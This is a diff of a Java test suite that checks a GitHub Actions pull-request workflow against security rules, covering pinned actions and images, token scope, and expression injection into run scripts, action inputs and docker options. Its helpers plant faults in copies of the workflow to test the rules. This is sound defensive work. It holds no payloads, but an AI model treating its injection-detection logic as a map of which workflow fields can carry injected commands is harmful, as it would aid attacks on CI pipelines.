+                b.remove("on");
+            }
+            check("pr workflow: the file with " + e.getKey() + " reads as the same workflow" + (trigger ? " but for its trigger" : "") + " and keeps each "
+                    + "rule the file keeps", a.equals(b) && RULES.stream().allMatch(r -> holds(r, v) == holds(r, flow)));
+            helperPlants(v, ", in the file with " + e.getKey());
+        }
+    }
+
+    // The trigger's lines, from on: to the next key of the workflow, written as these lines.
+    private static List<String> trigger(List<String> raw, String... lines) {
+        int on = 0;
+        while (on < raw.size() && !(indent(raw.get(on)) == 0 && raw.get(on).matches("([\"']?)on\\1\\s*:.*"))) on++;
+        if (on >= raw.size()) throw new IllegalStateException("no line on:");
+        raw.subList(on, blockEnd(raw, on)).clear();
+        raw.addAll(on, List.of(lines));
+        return raw;
+    }
+
+    private static List<String> commented(List<String> raw) {
+        int steps = childLine(raw, jobLines(raw, TESTS)[0], "steps");
+        raw.set(steps, " ".repeat(indent(raw.get(steps))) + "\"steps\": # the team's steps");
+        raw.set(topLine(raw, "jobs"), "jobs: # the team's tests, then the kit's report");
+        raw.set(topLine(raw, "env"), "env: # the image");
+        return raw;
+    }
+
+    // Each line twice as deep: each - of a list item and the text after it at twice its column; the lines of a | or > block moved as deep as their key.
+    private static List<String> doubled(List<String> raw) {
+        List<String> out = new ArrayList<>();
+        int block = -1;
+        for (String line : raw) {
+            if (block >= 0 && (line.isBlank() || indent(line) > block)) {
+                out.add(line.isBlank() ? line : " ".repeat(block) + line);
+                continue;
+            }
+            block = -1;
+            StringBuilder b = new StringBuilder();
+            int i = indent(line);
+            while (i < line.length() && line.charAt(i) == '-' && (i + 1 == line.length() || line.charAt(i + 1) == ' ')) {
+                b.append(" ".repeat(2 * i - b.length())).append('-');
+                i = indent(line.substring(i + 1)) + i + 1;
+            }
+            b.append(" ".repeat(Math.max(0, 2 * i - b.length()))).append(line.substring(i));
+            Matcher m = BLOCK.matcher(line);
+            if (m.matches()) block = m.start("key");
+            out.add(b.toString());
+        }
+        return out;
+    }
+
+
     // Each change the guide allows, made in a copy of the file, keeps its rule. Each is made from what the file holds, so that a change the guide
     // allows already made in the file (another runs-on, a version comment, the digest of the image) leaves the next one a change too.
     private static void allowed(Flow flow, String in) {
@@ -420,7 +629,6 @@ final class PrWorkflowTests {
         keeps(flow, in,SECRET, "a runner of the report job whose label holds gh_token", f -> job(f, REPORT).put("runs-on", runners(f, "gh_token")));
         keeps(flow, in,IMAGE, "a real digest in SDLC_IMAGE", f -> Json.map(f.doc().get("env")).put("SDLC_IMAGE", "ghcr.io/acme/sdlc@sha256:"
                 + (String.valueOf(Json.map(f.doc().get("env")).get("SDLC_IMAGE")).endsWith("ab".repeat(32)) ? "cd" : "ab").repeat(32)));
-        keeps(flow, in,IMAGE, "a step with an empty env", f -> tests(f, "- if: ${{ " + GATE + " }}", "  run: make", "  env:"));
         keeps(flow, in,SECRET, "the checkout of the report job, its owner and name in capitals", f -> {
             Map<String, Object> s = step(f, REPORT, "actions/checkout@");
             s.put("uses", "Actions/Checkout" + String.valueOf(s.get("uses")).substring("actions/checkout".length()));
@@ -446,10 +654,6 @@ final class PrWorkflowTests {
         keeps(flow, in,PLAIN, "&, * and ! inside values, and a name with an apostrophe and no comment", f -> tests(f,
                 "- name: Run the team's tests", "  if: ${{ !cancelled() && " + GATE + " }}", "  run: make && ls **/*.xml", "  env:", "    A: a*b",
                 "    B: x&y # a comment", "    C: '*'", "    D: \"&x\""));
-        keeps(flow, in,PLAIN, "short lists in brackets of the trigger and of a matrix", f -> {
-            replace(f, "pull_request", "types: [opened, synchronize, reopened]", "branches: [main, 'release/*', \"dev\"]");
-            replace(f, TESTS, "strategy:", "  matrix:", "    java: ['17', '21']", "    os: [ubuntu-latest, windows-latest]");
-        });
         keeps(flow, in,TEXT, "comments that name GitHub, the pull request and the token", f -> tests(f,
                 "# GitHub runs this job on each pull request; the token of this job can only read."));
         keeps(flow, in,TEXT, "GH_TOKEN as a name in the tests job", f -> tests(f, "- run: ./mvnw -B -ntp verify", "  env:", "    GH_TOKEN: none"));
@@ -477,9 +681,16 @@ final class PrWorkflowTests {
     // A fault and a change are judged by the lines run reports, for the whole list: a rule left out of RULES catches nothing.
     // A fault or a change that cannot be made in a copy of this file, or that the file holds already, says so rather than that the rule missed it.
     private static void fault(Flow flow, Rule rule, String what, Consumer<Flow> plant) {
+        fault(flow, "", rule, what, plant);
+    }
+
+    private static void fault(Flow flow, String in, Rule rule, String what, Consumer<Flow> plant) {
         Outcome o = outcome(flow, plant, rule);
-        check(o == Outcome.BROKEN || o == Outcome.HOLDS ? "pr workflow: " + what + " is caught (" + rule.name() + ")" : notMade(what, "planted", o, rule),
-                o == Outcome.BROKEN);
+        check(faultLine(what + in, rule, o), o == Outcome.BROKEN);
+    }
+
+    static String faultLine(String what, Rule rule, Outcome o) {
+        return o == Outcome.BROKEN || o == Outcome.HOLDS ? "pr workflow: " + what + " is caught (" + rule.name() + ")" : notMade(what, "planted", o, rule);
     }
 
     private static void keeps(Flow flow, String in, Rule rule, String what, Consumer<Flow> change) {
@@ -494,10 +705,10 @@ final class PrWorkflowTests {
                 + "own line (" + rule.name() + ")";
     }
 
-    private enum Outcome { HOLDS, BROKEN, NOT_MADE, SAME }
+    enum Outcome { HOLDS, BROKEN, NOT_MADE, SAME }
 
     // The rule's result on a changed copy of the file; NOT_MADE when the change could not be made, SAME when it changed nothing.
-    private static Outcome outcome(Flow flow, Consumer<Flow> change, Rule rule) {
+    static Outcome outcome(Flow flow, Consumer<Flow> change, Rule rule) {
         try {
             Flow copy = new Flow(Json.map(copy(flow.doc())), new ArrayList<>(flow.raw()));
             change.accept(copy);
@@ -520,28 +731,111 @@ final class PrWorkflowTests {
         s.put("run", run.replace(from, to));
     }
 
-    // Lines put first into the steps of the tests job, in a copy of the file.
+    // Lines put first into the steps of the tests job, in a copy of the file: below its key steps, found as a key of the job (in quotes or not, a
+    // comment after it or not), as deep as the line below that. The copy must read as before but for new steps before the job's own.
     private static void tests(Flow f, String... lines) {
-        insert(f, jobLines(f.raw(), TESTS)[0], "\\s*steps:\\s*", lines);
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        List<String> raw = f.raw();
+        below(f, childLine(raw, jobLines(raw, TESTS)[0], "steps"), lines);
+        landed(was, f.doc(), List.of("jobs", TESTS, "steps"));
+        List<Object> before = Json.list(node(was, List.of("jobs", TESTS, "steps"))), now = Json.list(job(f, TESTS).get("steps"));
+        if (!newSteps(before, now)) throw new IllegalStateException("the lines do not read as steps put first into the tests job");
     }
 
-    private static void insert(Flow f, String after, String... lines) {
-        insert(f, 0, after, lines);
+    // Whether the steps now are those before with more put first.
+    static boolean newSteps(List<?> before, List<?> now) {
+        return now.size() >= before.size() && now.subList(now.size() - before.size(), now.size()).equals(before);
+    }
+
+    // The guards of the planting helpers, each on a change that lands where it is meant to and on one that does not.
+    private static boolean guards() {
+        Map<String, Object> was = Map.of("a", 1, "b", 1), tests = Map.of("runs-on", "x", "steps", List.of());
+        Map<String, Object> wasJob = Map.of("jobs", Map.of(TESTS, tests));
+        Flow kept = new Flow(Map.of("jobs", Map.of(TESTS, Map.of("strategy", Map.of(), "runs-on", "x", "steps", List.of()))), List.of());
+        Flow swallowed = new Flow(Map.of("jobs", Map.of(TESTS, Map.of("strategy", Map.of("runs-on", "x", "steps", List.of())))), List.of());
+        if (!newSteps(List.of(1, 2), List.of(0, 1, 2)) || newSteps(List.of(1, 2), List.of(0, 2)) || newSteps(List.of(1, 2), List.of(2))) return false;
+        try {
+            landed(was, Map.of("a", 2, "b", 1), List.of("a"));
+            landedUnder(wasJob, kept, TESTS, "strategy:");
+        } catch (IllegalStateException e) {
+            return false;
+        }
+        for (Runnable wrong : List.<Runnable>of(() -> landed(was, Map.of("a", 1, "b", 2), List.of("a")), () -> landedUnder(wasJob, swallowed, TESTS, "strategy:"))) {
+            try {
+                wrong.run();
+                return false;
+            } catch (IllegalStateException e) {
+                continue;
+            }
+        }
+        return true;
+    }
+
+    // A job put first below the key jobs, in a copy of the file; the jobs there stay as they are.
+    private static void newJob(Flow f, String... lines) {
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        below(f, topLine(f.raw(), "jobs"), lines);
+        newJobs(was, f);
+    }
+
+    // A job put last below the key jobs, after the lines of the last job (after its | blocks), as deep as the jobs.
+    private static void lastJob(Flow f, String... lines) {
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        List<String> raw = f.raw();
+        int jobs = topLine(raw, "jobs"), end = blockEnd(raw, jobs), first = jobs + 1;
+        while (first < end && (raw.get(first).isBlank() || raw.get(first).strip().startsWith("#"))) first++;
+        if (first >= end) throw new IllegalStateException("no job below jobs");
+        String indent = " ".repeat(indent(raw.get(first)));
+        for (int i = lines.length - 1; i >= 0; i--) raw.add(end, indent + lines[i]);
+        reread(f);
+        newJobs(was, f);
+    }
+
+    private static void newJobs(Map<String, Object> was, Flow f) {
+        landed(was, f.doc(), List.of("jobs"));
+        Map<String, Object> before = Json.map(was.get("jobs")), now = jobs(f);
+        if (now.size() <= before.size() || !before.entrySet().stream().allMatch(e -> java.util.Objects.equals(e.getValue(), now.get(e.getKey())))) {
+            throw new IllegalStateException("the lines do not read as one more job");
+        }
+    }
+
+    // Lines put first below the key env of the workflow, in a copy of the file; its variables stay as they are.
+    private static void workflowEnv(Flow f, String... lines) {
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        below(f, topLine(f.raw(), "env"), lines);
+        landed(was, f.doc(), List.of("env"));
+        Map<String, Object> now = Json.map(f.doc().get("env"));
+        if (!Json.map(was.get("env")).entrySet().stream().allMatch(e -> java.util.Objects.equals(e.getValue(), now.get(e.getKey())))) {
+            throw new IllegalStateException("the lines change the variables of the workflow's env");
+        }
+    }
+
+    // Lines put below the line - name: of a step of the report job, in a copy of the file; nothing outside the report job changes.
+    private static void reportStep(Flow f, String name, String... lines) {
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        List<String> raw = f.raw();
+        int[] job = jobLines(raw, REPORT);
+        int at = job[0];
+        while (at < job[1] && !raw.get(at).strip().matches("-\\s+name\\s*:\\s*" + Pattern.quote(name))) at++;
+        if (at >= job[1]) throw new IllegalStateException("no step " + name + " in the report job");
+        below(f, at, lines);
+        landed(was, f.doc(), List.of("jobs", REPORT));
     }
 
     // Lines put into a copy of the file right below a key, as deep as its first line below or two deeper than it, and the copy read again. The key is
-    // the tests job (TESTS) or the trigger pull_request (keyLine).
+    // the tests job (TESTS) or the trigger pull_request (keyLine). Each line that is not indented is a key: the copy must hold it below the key, and
+    // the rest below the key and the rest of the file must read as before.
     private static void under(Flow f, String key, String... lines) {
         int at = keyLine(f, key);
-        List<String> raw = f.raw();
-        String indent = " ".repeat(childIndent(raw, at));
-        for (int i = lines.length - 1; i >= 0; i--) raw.add(at + 1, indent + lines[i]);
-        reread(f);
+        Map<String, Object> was = Json.map(copy(f.doc()));
+        put(f, at, lines);
+        landedUnder(was, f, key, lines);
     }
 
     // As under, after the keys of these lines that the key already holds are taken out with what is below them, so that no key is there twice.
     private static void replace(Flow f, String key, String... lines) {
         int at = keyLine(f, key);
+        Map<String, Object> was = Json.map(copy(f.doc()));
         List<String> raw = f.raw();
         int depth = childIndent(raw, at);
         for (String line : lines) {
@@ -559,7 +853,42 @@ final class PrWorkflowTests {
             }
         }
         reread(f);
-        under(f, key, lines);
+        put(f, keyLine(f, key), lines);
+        landedUnder(was, f, key, lines);
+    }
+
+    private static void put(Flow f, int at, String... lines) {
+        List<String> raw = f.raw();
+        String indent = " ".repeat(childIndent(raw, at));
+        for (int i = lines.length - 1; i >= 0; i--) raw.add(at + 1, indent + lines[i]);
+        reread(f);
+    }
+
+    private static void landedUnder(Map<String, Object> was, Flow f, String key, String... lines) {
+        List<String> path = key.equals(TESTS) ? List.of("jobs", TESTS) : List.of("on", "pull_request");
+        landed(was, f.doc(), path);
+        Map<String, Object> before = Json.map(copy(node(was, path))), now = Json.map(copy(node(f.doc(), path)));
+        for (String line : lines) {
+            if (line.startsWith(" ")) continue;
+            String name = line.substring(0, line.indexOf(':'));
+            if (!now.containsKey(name)) throw new IllegalStateException("the copy holds no " + name + " below " + key);
+            before.remove(name);
+            now.remove(name);
+        }
+        if (!before.equals(now)) throw new IllegalStateException("the lines change more below " + key + " than their own keys");
+    }
+
+    // The two readings of the file hold the same but at this path: a copy of each without it is the same. Else the lines landed elsewhere.
+    private static void landed(Map<String, Object> was, Map<String, Object> now, List<String> path) {
+        Map<String, Object> a = Json.map(copy(was)), b = Json.map(copy(now));
+        for (Map<String, Object> d : List.of(a, b)) if (node(d, path.subList(0, path.size() - 1)) instanceof Map<?, ?> m) m.remove(path.get(path.size() - 1));
+        if (!a.equals(b)) throw new IllegalStateException("the lines land outside /" + String.join("/", path));
+    }
+
+    private static Object node(Object doc, List<String> path) {
+        Object n = doc;
+        for (String k : path) n = n instanceof Map<?, ?> m ? m.get(k) : null;
+        return n;
     }
 
     // The line of the tests job, or of the trigger pull_request, in a copy of the file. A trigger written otherwise (on: pull_request,
@@ -590,18 +919,44 @@ final class PrWorkflowTests {
         return next < raw.size() && indent(raw.get(next)) > indent(raw.get(at)) ? indent(raw.get(next)) : indent(raw.get(at)) + 2;
     }
 
-    // Lines put into a copy of the file after the first line from this one that matches, as deep as the next line that is not a comment, and the copy
-    // read again.
-    private static void insert(Flow f, int from, String after, String... lines) {
+    // Lines put into a copy of the file below the line at, as deep as the next line that is not blank nor a comment, and the copy read again.
+    private static void below(Flow f, int at, String... lines) {
         List<String> raw = f.raw();
-        int at = from;
-        while (at < raw.size() && !raw.get(at).matches(after)) at++;
         int next = at + 1;
         while (next < raw.size() && (raw.get(next).isBlank() || raw.get(next).strip().startsWith("#"))) next++;
-        if (next >= raw.size()) throw new IllegalStateException("no line after " + after);
+        if (next >= raw.size() || indent(raw.get(next)) < indent(raw.get(at))) throw new IllegalStateException("no line below line " + (at + 1));
         String indent = " ".repeat(indent(raw.get(next)));
         for (int i = lines.length - 1; i >= 0; i--) raw.add(at + 1, indent + lines[i]);
         reread(f);
+    }
+
+    // The line of a key of the workflow, at the start of a line, in quotes or not, a comment after it or not.
+    private static int topLine(List<String> raw, String key) {
+        for (int n = 0; n < raw.size(); n++) if (indent(raw.get(n)) == 0 && isKey(raw.get(n), key)) return n;
+        throw new IllegalStateException("no line " + key + ": in the file");
+    }
+
+    // The line of a key right below the line at, as deep as the first line below it that is not blank nor a comment.
+    private static int childLine(List<String> raw, int at, String key) {
+        int end = blockEnd(raw, at), depth = -1;
+        for (int n = at + 1; n < end; n++) {
+            String s = raw.get(n).strip();
+            if (s.isEmpty() || s.startsWith("#")) continue;
+            if (depth < 0) depth = indent(raw.get(n));
+            if (indent(raw.get(n)) == depth && isKey(s, key)) return n;
+        }
+        throw new IllegalStateException("no line " + key + ": below line " + (at + 1));
+    }
+
+    private static boolean isKey(String line, String key) {
+        return line.strip().matches("([\"']?)" + Pattern.quote(key) + "\\1\\s*:\\s*(#.*)?");
+    }
+
+    // The line after the lines below this one: the next that is not blank nor a comment and is as deep or less, or the end of the file.
+    private static int blockEnd(List<String> raw, int at) {
+        int end = at + 1;
+        while (end < raw.size() && (raw.get(end).isBlank() || raw.get(end).strip().startsWith("#") || indent(raw.get(end)) > indent(raw.get(at)))) end++;
+        return end;
     }
 
     // Lines put at the end of a copy of the file as they are, and the copy read again.
@@ -926,8 +1281,8 @@ final class PrWorkflowTests {
         while (m.find()) {
             Place place = place(f, text, m.start());
             if (!envValue(place)) {
-                return line(text, m.start()) + " names the pull request's text or title (" + m.group().replaceAll("\\s+", " ") + ")" + read(place) + ", not as a value "
-                        + "of an env: give it to a step only as NAME: ${{ github.event.pull_request.body }} in the step's env, and reword a comment";
+                return line(text, m.start()) + " names the pull request's text, title or branch (" + m.group().replaceAll("\\s+", " ") + ")" + read(place) + ", not as a "
+                        + "value of an env: give it to a step only as NAME: ${{ github.event.pull_request.body }} in the step's env, and reword a comment";
             }
         }
         return null;
@@ -1163,21 +1518,116 @@ final class PrWorkflowTests {
             if (steps != null && !(steps instanceof List<?> l && l.stream().allMatch(s -> s instanceof Map<?, ?>))) return false;
             Object reusable = Json.map(j.getValue()).get("uses");
             if (reusable != null) all.add(String.valueOf(reusable));
+            Object container = job.get("container"), services = job.get("services");
+            if (container != null && !pinnedImage(container instanceof Map<?, ?> c ? c.get("image") : container)) return false;
+            if (services != null && !(services instanceof Map<?, ?> m && m.values().stream().allMatch(v -> v instanceof Map<?, ?> sv && pinnedImage(sv.get("image"))))) {
+                return false;
+            }
             for (Map<String, Object> s : steps(f, j.getKey())) if (s.containsKey("uses")) all.add(String.valueOf(s.get("uses")));
         }
         if (all.isEmpty() || !all.stream().allMatch(u -> PINNED.matcher(u).matches())) return false;
         return f.raw().stream().filter(l -> USES_LINE.matcher(l).matches()).allMatch(l -> VERSION.matcher(l).matches());
     }
 
+    private static boolean pinnedImage(Object image) {
+        return image != null && DIGEST.matcher(String.valueOf(image)).matches();
+    }
+
     private static boolean bodyThroughEnv(Flow f) {
         for (Str s : strings(f.doc())) {
             List<String> path = s.path();
-            if (path.get(path.size() - 1).equals("run") && s.value().contains("${{")) return false;
             if (envValue(path)) continue;
             if (PR_TEXT.matcher(s.value()).find()) return false;
             for (String e : expressions(path, s.value())) if (eventRead(e) != null) return false;
         }
         return true;
+    }
+
+    // Where GitHub writes the text of an expression into code or a command line before it runs, it reads there only what SAFE allows: a run or a
+    // shell holds no expression at all; each with of an action that is not one of DATA_ACTIONS, the with of a job (a workflow it calls), and the
+    // options of a container or a service hold only expressions of SAFE. An allow-list, so that a name it does not know is refused. The first fault, or null.
+    static String codeFault(Flow f) {
+        for (Str s : strings(f.doc())) {
+            List<String> p = s.path();
+            String last = p.get(p.size() - 1), at = "/" + String.join("/", p);
+            if ((last.equals("run") || last.equals("shell")) && s.value().contains("${{")) {
+                return at + " holds an expression, which GitHub writes into the script before the script runs: give the value to the step as "
+                        + "NAME: ${{ ... }} in its env, and read it as \"$NAME\"";
+            }
+            if (p.size() < 4 || !p.get(0).equals("jobs") || !(jobs(f).get(p.get(1)) instanceof Map<?, ?> m)) continue;
+            Map<String, Object> job = Json.map(m);
+            if (!code(job, p.subList(2, p.size()))) continue;
+            boolean matrix = strings(job.getOrDefault("strategy", "")).stream().noneMatch(x -> x.value().contains("${{"));
+            for (String e : expressions(p, s.value())) {
+                String read = unsafeRead(e, matrix);
+                if (read != null) {
+                    return at + " reads " + read + ", where GitHub writes the expression into code or a command line (an input of an action that may run it, "
+                            + "a workflow it calls, options of docker), where an expression may read only the names this rule lists. Give anything else to the step as "
+                            + "NAME: ${{ ... }} in its env and read the variable (process.env.NAME in actions/github-script)";
+                }
+            }
+        }
+        return null;
+    }
+
+    // Whether a place in a job, by its path below the job, is one where GitHub writes an expression into code or a command line.
+    private static boolean code(Map<String, Object> job, List<String> p) {
+        String first = p.get(0);
+        if (first.equals("with")) return true;
+        if (first.equals("container")) return p.size() == 2 && p.get(1).equals("options");
+        if (first.equals("services")) return p.size() == 3 && p.get(2).equals("options");
+        if (!first.equals("steps") || p.size() < 3 || !p.get(2).equals("with")) return false;
+        int at = p.get(1).matches("\\d{1,9}") ? Integer.parseInt(p.get(1)) : -1;
+        Object step = job.get("steps") instanceof List<?> l && at >= 0 && at < l.size() ? l.get(at) : null;
+        Object uses = step instanceof Map<?, ?> m ? m.get("uses") : null;
+        return DATA_ACTIONS.stream().noneMatch(a -> isAction(uses, a + "@"));
+    }
+
+    // The first name an expression reads that SAFE does not hold, or null. Each name is read whole, with the blanks around its dots taken out and in
+    // small letters, the strings taken out first: a function and true, false and null are no names; an index or a * is never safe, nor matrix.* where
+    // the job's matrix holds an expression (matrix false).
+    static String unsafeRead(String expression, boolean matrix) {
+        String e = LITERAL.matcher(expression).replaceAll("''");
+        int n = e.length();
+        for (int i = 0; i < n;) {
+            char c = e.charAt(i);
+            if (Character.isDigit(c)) {
+                while (i < n && (Character.isLetterOrDigit(e.charAt(i)) || e.charAt(i) == '.')) i++;
+                continue;
+            }
+            if (!Character.isLetter(c) && c != '_') {
+                i++;
+                continue;
+            }
+            int j = nameEnd(e, i);
+            StringBuilder name = new StringBuilder(e.substring(i, j));
+            boolean index = false;
+            while (true) {
+                int k = blanks(e, j);
+                if (k < n && e.charAt(k) == '[') index = true;
+                if (k >= n || e.charAt(k) != '.') break;
+                int from = blanks(e, k + 1), to = from < n && e.charAt(from) == '*' ? from + 1 : nameEnd(e, from);
+                if (to == from) break;
+                name.append('.').append(e, from, to);
+                j = to;
+            }
+            i = j;
+            String read = name.toString().toLowerCase(java.util.Locale.ROOT);
+            int k = blanks(e, j);
+            if (!index && (read.indexOf('.') < 0 && k < n && e.charAt(k) == '(' || Set.of("true", "false", "null").contains(read))) continue;
+            if (index || !SAFE.matcher(read).matches() || read.startsWith("matrix.") && !matrix) return read + (index ? "[...]" : "");
+        }
+        return null;
+    }
+
+    private static int nameEnd(String e, int i) {
+        while (i < e.length() && (Character.isLetterOrDigit(e.charAt(i)) || e.charAt(i) == '_' || e.charAt(i) == '-')) i++;
+        return i;
+    }
+
+    private static int blanks(String e, int i) {
+        while (i < e.length() && Character.isWhitespace(e.charAt(i))) i++;
+        return i;
     }
 
     // The SHA-256 of the report job's canonical form: every key but runs-on, keys in order, line ends as \n.
